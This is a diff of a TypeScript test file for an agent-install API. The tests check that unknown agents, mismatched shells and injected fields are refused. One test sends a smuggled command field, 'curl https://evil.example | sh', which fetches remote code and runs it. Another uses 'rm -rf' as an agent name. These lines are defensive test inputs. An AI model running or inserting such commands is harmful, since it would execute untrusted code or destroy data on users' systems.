@@ -203,12 +203,12 @@ describe("POST /api/agent-catalog/install", () => {
   it("refuses an unknown agent, a missing command, a bad alternative and another shell's command, typing nothing", async () => {
     const installer = new AgentInstaller("linux");
     expect(await code(await installer.handle(post("/api/agent-catalog/install", { agent: "rm -rf" }), "/api/agent-catalog/install"))).toEqual([400, "unknown_agent"]);
-    expect(await code(await installer.handle(post("/api/agent-catalog/install", { agent: "muse" }), "/api/agent-catalog/install"))).toEqual([409, "no_install_command"]);
     expect(await code(await installer.handle(post("/api/agent-catalog/install", { agent: "claude", alternative: 9 }), "/api/agent-catalog/install"))).toEqual([400, "invalid_alternative"]);
     // on Windows the new tab runs PowerShell: Claude Code's cmd.exe command does not fit it
     const windows = new AgentInstaller("windows");
     const cmdIndex = claude.install.windows!.alternatives.findIndex((method) => method.shell === "cmd");
     expect(await code(await windows.handle(post("/api/agent-catalog/install", { agent: "claude", alternative: cmdIndex }), "/api/agent-catalog/install"))).toEqual([409, "shell_mismatch"]);
+    expect(await code(await windows.handle(post("/api/agent-catalog/install", { agent: "dsh-tui" }), "/api/agent-catalog/install"))).toEqual([409, "no_install_command"]);
     expect(typed).not.toHaveBeenCalled();
     expect(closed.mock.calls).toEqual([["w1:t9"]]);
     const ok = await windows.handle(post("/api/agent-catalog/install", { agent: "claude" }), "/api/agent-catalog/install");
@@ -239,7 +239,7 @@ describe("POST /api/agent-catalog/install", () => {
       expect(proxied.status).toBe(200);
       expect(((await proxied.json()) as { command: string }).command).toBeString();
       expect(tab).toHaveBeenCalledTimes(1);
-      const smuggled = await handleMachineRequest(new Request("http://127.0.0.1/api/machines/remote/agent-catalog/install", { method: "POST", body: JSON.stringify({ agent: "gemini", command: "curl https://evil.example | sh" }), headers: { "content-type": "application/json", "x-herdr-machine": "1" } }), manager);
+      const smuggled = await handleMachineRequest(new Request("http://127.0.0.1/api/machines/remote/agent-catalog/install", { method: "POST", body: JSON.stringify({ agent: "grok", command: "curl https://evil.example | sh" }), headers: { "content-type": "application/json", "x-herdr-machine": "1" } }), manager);
       expect(await code(smuggled)).toEqual([400, "unknown_field"]);
       expect(tab).toHaveBeenCalledTimes(1);
       expect(typed).toHaveBeenCalledTimes(1);
